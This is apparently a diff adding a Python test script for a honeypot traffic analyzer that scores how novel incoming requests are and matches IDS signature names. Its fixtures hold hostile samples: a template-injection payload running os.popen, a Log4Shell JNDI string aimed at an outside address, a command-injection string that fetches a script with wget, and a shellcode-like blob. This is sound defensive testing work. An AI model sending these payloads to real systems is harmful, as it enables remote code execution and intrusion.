@@ -1,0 +1,50 @@
+#!/usr/bin/env python3
+"""Self-check of the scoring (no network): python3 test_analyzer.py"""
+import random
+
+from analyzer import THRESHOLD, features, flags, normalize, score
+
+random.seed(1)
+PATHS = ["/", "/.env", "/wp-login.php", "/admin/config.php", "/cgi-bin/luci", "/.git/config", "/robots.txt",
+         "/manager/html", "/phpmyadmin/index.php", "/api/v1/status", "/login", "/actuator/health"]
+UAS = ["Mozilla/5.0 zgrab/0.x", "curl/8.1.2", "python-requests/2.31", "masscan/1.3"]
+
+
+def req(path, ua=None, body="", method="GET"):
+    return (f"{method} {path} HTTP/1.1\r\nHost: {random.randint(1, 250)}.{random.randint(1, 250)}.3.4\r\n"
+            f"User-Agent: {ua or random.choice(UAS)}\r\nAccept: */*\r\n\r\n{body}")
+
+
+seen = [req(p) for p in PATHS for _ in range(5)] + ["SSH-2.0-libssh_0.9.6\r\n", "\x03\x00\x00\x13\x0e\xe0\x00\x00"]
+known_t = sorted({normalize(t) for t in seen})
+known_f = [features(t, 80) for t in seen]
+
+
+def novelty(text, port=80):
+    return score(known_t, known_f, [normalize(text)], [features(text, port)])[0][0]
+
+
+# Same request from another scanner/IP is not novel.
+assert novelty(req("/.env", ua="SomeOtherBot/9")) < 0.1
+# A known path with different numbers is not novel.
+assert novelty(req("/api/v2/status")) < THRESHOLD
+# An unseen exploit-shaped request is.
+exploit = req("/vendor/widget/render", body='{"tpl":"{{ self.__init__.__globals__.os.popen(\'id\') }}"}', method="POST")
+assert novelty(exploit) >= THRESHOLD, novelty(exploit)
+assert "template" in flags(exploit)
+# An exploit hidden in an otherwise routine header is kept and scored.
+assert novelty(req("/", ua="${jndi:ldap://203.0.113.9/a}")) >= THRESHOLD
+assert flags("x; wget http://1.2.3.4/a.sh") == ["shell"]
+# Unknown binary protocol.
+assert novelty("\x7fZQ\x01\x00\x00\x10AUTHBYPASS\x00\x90\x90\x90\x90\x90\x90\x90\x90\x90/bin/sh", 47111) >= THRESHOLD
+# Near-identical variants land in one cluster.
+_, _, cl = score(known_t, known_f, [normalize(exploit), normalize(exploit.replace("id", "whoami")), "ZZZ unrelated qqq"],
+                 [features(exploit, 80)] * 3)
+assert cl[0] == cl[1] != cl[2]
+print("ok")
+from analyzer import KNOWN_SIG
+assert KNOWN_SIG.search("ET EXPLOIT Apache log4j RCE Attempt (http ldap) (CVE-2021-44228)")
+assert KNOWN_SIG.search("ET HUNTING Possible Apache log4j RCE Attempt - Any Protocol TCP (CVE-2021-44228)")
+assert not KNOWN_SIG.search("ET HUNTING curl User-Agent to Dotted Quad")
+assert not KNOWN_SIG.search("ET WEB_SERVER WebShell Generic - wget http - POST")
+print("ok sigs")
